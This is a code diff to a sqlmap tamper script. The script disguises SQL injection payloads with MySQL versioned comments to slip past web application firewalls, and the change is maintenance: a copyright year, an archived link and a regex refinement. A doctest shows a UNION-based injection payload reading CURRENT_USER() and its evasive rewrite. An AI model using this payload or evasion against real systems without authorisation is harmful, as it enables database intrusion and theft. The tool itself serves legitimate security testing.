@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -33,7 +33,7 @@ def tamper(payload, **kwargs):
         * Useful to bypass several web application firewalls when the
           back-end database management system is MySQL
         * Used during the ModSecurity SQL injection challenge,
-          http://modsecurity.org/demo/challenge.html
+          https://web.archive.org/web/20140108003637/http://modsecurity.org/demo/challenge.html
 
     >>> tamper("1' UNION ALL SELECT CONCAT(CHAR(58,107,112,113,58),IFNULL(CAST(CURRENT_USER() AS CHAR),CHAR(32)),CHAR(58,97,110,121,58)), NULL, NULL# AND 'QDWa'='QDWa")
     "1'/*!0UNION/*!0ALL/*!0SELECT/*!0CONCAT(/*!0CHAR(58,107,112,113,58),/*!0IFNULL(CAST(/*!0CURRENT_USER()/*!0AS/*!0CHAR),/*!0CHAR(32)),/*!0CHAR(58,97,110,121,58)),/*!0NULL,/*!0NULL#/*!0AND 'QDWa'='QDWa"
@@ -49,7 +49,7 @@ def tamper(payload, **kwargs):
     retVal = payload
 
     if payload:
-        retVal = re.sub(r"(?:^|(?<=\W))(?P<word>[A-Za-z_]+)(?=\W|\Z)", process, retVal)
+        retVal = re.sub(r"(?:^|(?<=[^\w@]))(?P<word>[A-Za-z_]+)(?=\W|\Z)(?!(?:[\w $@.-]*\w)?%?[`\"'\]])", process, retVal)
         retVal = retVal.replace(" /*!0", "/*!0")
 
     return retVal
